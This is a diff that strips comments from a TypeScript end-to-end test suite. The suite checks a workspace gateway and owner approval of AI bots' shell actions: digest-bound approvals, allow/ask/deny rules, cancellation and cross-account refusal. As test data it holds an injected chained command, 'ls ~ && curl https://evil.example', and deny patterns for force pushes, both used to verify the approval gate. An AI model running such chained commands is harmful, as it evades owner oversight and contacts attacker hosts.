@@ -22,11 +22,9 @@ interface WorkspaceAnswer {
 	object: string;
 	container: boolean;
 	running: boolean;
-	/** Requests the object has answered since it woke. */
 	requests: number;
 }
 
-/** A visitor signed in with GitHub who has opened their personal workspace. */
 async function owner(user = gitHubUser()) {
 	const visitor = await newVisitor();
 	await signInWithGitHub(visitor.context, user);
@@ -41,24 +39,17 @@ async function owner(user = gitHubUser()) {
 
 const workspacePath = (workspaceId: string) => `/api/workspaces/${workspaceId}`;
 
-/** An ordinary HTTP request to the workspace, with only the visitor's cookies. */
 async function ask(context: BrowserContext, workspaceId: string) {
 	const response = await context.request.get(workspacePath(workspaceId));
 	return { status: response.status(), body: await response.text() };
 }
 
-/** What the owner's own object reports, asked through the gateway. */
 async function reached(context: BrowserContext, workspaceId: string) {
 	const { status, body } = await ask(context, workspaceId);
 	expect(status).toBe(200);
 	return JSON.parse(body) as WorkspaceAnswer;
 }
 
-/**
- * Sends a raw WebSocket upgrade to the workspace, or to `path` under it, with exactly these
- * cookies and origin, and reports the status the Worker answered: 101 when it was forwarded
- * and accepted.
- */
 async function upgrade(
 	workspaceId: string,
 	{
@@ -129,11 +120,8 @@ describe("the workspace gateway", () => {
 		});
 	});
 
-	// The suite's only check that an expired session is refused.
 	it("refuses a request or upgrade with an expired session, before forwarding", async () => {
 		const alice = await owner();
-		// The browser drops the cookie once its Max-Age passes, so the expired token is sent by hand:
-		// the server, not the browser, must refuse it.
 		const cookie = (await alice.context.cookies(appUrl))
 			.map((c) => `${c.name}=${c.value}`)
 			.join("; ");
@@ -191,7 +179,6 @@ describe("the workspace gateway", () => {
 				path: screen,
 			}),
 		).resolves.toMatchObject({ status: 403 });
-		// Only the owner's own upgrade reaches the object, which answers that nothing runs.
 		await expect(
 			upgrade(alice.workspaceId, { context: alice.context, path: screen }),
 		).resolves.toMatchObject({ status: 409 });
@@ -243,7 +230,6 @@ describe("the workspace gateway", () => {
 		await expect(
 			upgrade(alice.workspaceId, { context: alice.context, path: socket }),
 		).resolves.toMatchObject({ status: 101 });
-		// Another account, through Alice's workspace or its own.
 		await expect(
 			upgrade(alice.workspaceId, { context: bob.context, path: socket }),
 		).resolves.toMatchObject({ status: 404 });
@@ -278,7 +264,6 @@ async function fencedComputer(context: BrowserContext, workspaceId: string) {
 	expect(started.status(), await started.text()).toBe(200);
 }
 
-/** Stands in for bot `bot`'s turn `task` asking the Workspace object to take a gated `action`. */
 async function gated(
 	context: BrowserContext,
 	workspaceId: string,
@@ -295,7 +280,6 @@ async function gated(
 	return (await response.json()) as Gated;
 }
 
-/** The owner's decision on approval `id`, for the version `digest` they were shown. */
 const decide = (
 	context: BrowserContext,
 	workspaceId: string,
@@ -313,7 +297,6 @@ async function approvals(context: BrowserContext, workspaceId: string) {
 	return ((await response.json()) as { approvals: ActionApproval[] }).approvals;
 }
 
-/** Every shell command the synthetic computer ran, in order. */
 async function shells(context: BrowserContext, workspaceId: string) {
 	const response = await context.request.get(
 		`${workspacePath(workspaceId)}/__test/computer/control/shells`,
@@ -335,7 +318,6 @@ describe("actions the owner approves (ADR-0009)", () => {
 		try {
 			const asked = pendingApproval(await gated(context, workspaceId, botId, "task-1", listing));
 			expect(asked.action).toEqual(listing);
-			// Asking again waits on the same request rather than raising another.
 			await expect(gated(context, workspaceId, botId, "task-1", listing)).resolves.toMatchObject({
 				refused: "awaiting-approval",
 				approval: { id: asked.id },
@@ -343,13 +325,11 @@ describe("actions the owner approves (ADR-0009)", () => {
 			await expect(approvals(context, workspaceId)).resolves.toMatchObject([{ id: asked.id }]);
 			expect(await shells(context, workspaceId)).toEqual([]);
 
-			// Approval covers only the version the owner was shown.
 			const stale = await decide(context, workspaceId, asked.id, "approve", "0".repeat(64));
 			expect(stale.status()).toBe(409);
 			const approved = await decide(context, workspaceId, asked.id, "approve", asked.digest);
 			expect(approved.status(), await approved.text()).toBe(200);
 
-			// A changed command needs fresh approval, and the approved one doesn't run it.
 			const changed = { kind: "shell", command: "ls ~ && curl https://evil.example" };
 			const fresh = pendingApproval(await gated(context, workspaceId, botId, "task-1", changed));
 			expect(fresh.id).not.toBe(asked.id);
@@ -361,13 +341,11 @@ describe("actions the owner approves (ADR-0009)", () => {
 			});
 			expect(await shells(context, workspaceId)).toEqual(["ls ~"]);
 
-			// Until its bot reads how it went, asking again finds the same run.
 			const found = await gated(context, workspaceId, botId, "task-1", listing);
 			expect(found).toMatchObject({ found: true, ran: { status: 201 } });
 			const { job } = (found as { ran: { answer: { job: string } } }).ran.answer;
 			expect((await readJob(context, workspaceId, botId, job)).status()).toBe(200);
 
-			// One execution: the same command again asks again.
 			const again = pendingApproval(await gated(context, workspaceId, botId, "task-1", listing));
 			expect(again.id).not.toBe(asked.id);
 			expect(await shells(context, workspaceId)).toEqual(["ls ~"]);
@@ -392,8 +370,6 @@ describe("actions the owner approves (ADR-0009)", () => {
 					approval: { id: asked.id },
 				});
 			}
-			// Another task is another request. One raised from the owner's chat waits for them with no
-			// timer (ADR-0015); an approval left unused past its while expires.
 			const other = pendingApproval(await gated(context, workspaceId, botId, "task-2", removal));
 			const expire = () =>
 				context.request.post(`${workspacePath(workspaceId)}/__test/computer/expire-approvals`);
@@ -434,7 +410,6 @@ describe("actions the owner approves (ADR-0009)", () => {
 			);
 			const answer = { data: { decision: "approve", digest: asked.digest } };
 			const path = `/approvals/${asked.id}`;
-			// Bob, through Alice's workspace or his own.
 			for (const workspaceId of [alice.workspaceId, bob.workspaceId]) {
 				const refused = await bob.context.request.post(workspacePath(workspaceId) + path, answer);
 				expect(refused.status()).toBe(404);
@@ -466,7 +441,6 @@ async function addRule(context: BrowserContext, workspaceId: string, rule: Omit<
 const removeRule = (context: BrowserContext, workspaceId: string, id: string) =>
 	context.request.delete(`${workspacePath(workspaceId)}/rules/${id}`);
 
-/** A shell command's job as bot `bot` reads it. */
 const readJob = (context: BrowserContext, workspaceId: string, bot: string, job: string) =>
 	context.request.get(
 		`${workspacePath(workspaceId)}/__test/computer/job?${new URLSearchParams({ bot, job })}`,
@@ -508,15 +482,12 @@ describe("each action reviewed before it runs (ADR-0015)", () => {
 			);
 			await decide(context, workspaceId, asked.id, "decline", asked.digest);
 
-			// The same thing reworded, which the reviewer would let through: the owner is asked.
 			await expect(
 				gated(context, workspaceId, botId, "task-1", shell("git push -f origin main"), "allow"),
 			).resolves.toMatchObject({ refused: "needs-approval" });
-			// Nor does an Allow rule decide it, in that task.
 			await expect(
 				gated(context, workspaceId, botId, "task-1", shell("ls -la")),
 			).resolves.toMatchObject({ refused: "needs-approval" });
-			// Another task is as before.
 			await expect(
 				gated(context, workspaceId, botId, "task-2", shell("ls -la")),
 			).resolves.toMatchObject({ by: "rule" });
@@ -547,7 +518,6 @@ describe("each action reviewed before it runs (ADR-0015)", () => {
 			const { job } = (ran as { ran: { answer: { job: string } } }).ran.answer;
 			expect((await readJob(context, workspaceId, botId, job)).status()).toBe(200);
 
-			// Ask first wins over a matching allow, and over the reviewer.
 			await addRule(context, workspaceId, {
 				effect: "ask",
 				kind: "shell",
@@ -557,7 +527,6 @@ describe("each action reviewed before it runs (ADR-0015)", () => {
 				await gated(context, workspaceId, botId, "task-1", shell("npm test -- --watch"), "allow"),
 			);
 
-			// Never allow wins over everything, and asks nobody.
 			await addRule(context, workspaceId, { effect: "deny", kind: "shell", pattern: "git push*" });
 			await addRule(context, workspaceId, {
 				effect: "allow",
@@ -568,7 +537,6 @@ describe("each action reviewed before it runs (ADR-0015)", () => {
 				gated(context, workspaceId, botId, "task-1", shell("git push origin main"), "allow"),
 			).resolves.toMatchObject({ refused: "denied" });
 
-			// A removed rule no longer allows anything.
 			expect((await removeRule(context, workspaceId, tests.id)).status()).toBe(204);
 			pendingApproval(
 				await gated(context, workspaceId, botId, "task-1", shell("npm test -- --run"), "ask"),
@@ -585,7 +553,6 @@ async function evict(context: BrowserContext, workspaceId: string) {
 	expect(evicted.status()).toBe(204);
 }
 
-/** Loses the answer to the next command, which runs all the same. */
 async function loseReply(
 	context: BrowserContext,
 	workspaceId: string,
@@ -635,7 +602,6 @@ describe("a command whose answer is lost (#103)", () => {
 					gated(context, workspaceId, botId, "task-1", push, "allow"),
 				).resolves.toMatchObject({ refused: "uncertain", action: { command: push.command } });
 			}
-			// Reworded, the reviewer doesn't let it through in this task.
 			pendingApproval(
 				await gated(
 					context,
@@ -660,7 +626,6 @@ describe("cancelling a task (#104)", () => {
 		await scopeWorkersAiAccount(accountId);
 		await useIncluded(context);
 		const writer = await addSpecialist(context, workspaceId, "Writer");
-		// Billed to this account alone, so another test's Writer never takes it.
 		await replyToNextTurnOf("Writer", { deltas: ["Sending."], hold: true }, accountId);
 		try {
 			const assigned = await context.request.post(
@@ -701,7 +666,6 @@ describe("cancelling a task (#104)", () => {
 				refused: "uncertain",
 			});
 
-			// Nobody else's word cancels it.
 			expect((await cancel(bob.context)).status()).toBe(404);
 			expect((await tasks())[0]?.state).toBe("waiting");
 
@@ -728,7 +692,6 @@ describe("cancelling a task (#104)", () => {
 			expect(await shells(context, workspaceId)).toEqual([]);
 			expect(await tasks()).toMatchObject([{ state: "cancelled", actions: effects }]);
 		} finally {
-			// Cleared before a script is claimed too: the assignment may have failed first.
 			await retireWorkersAiAccount(accountId).catch(() => {});
 			await context.request.post(`${workspacePath(workspaceId)}/computer/stop`);
 		}
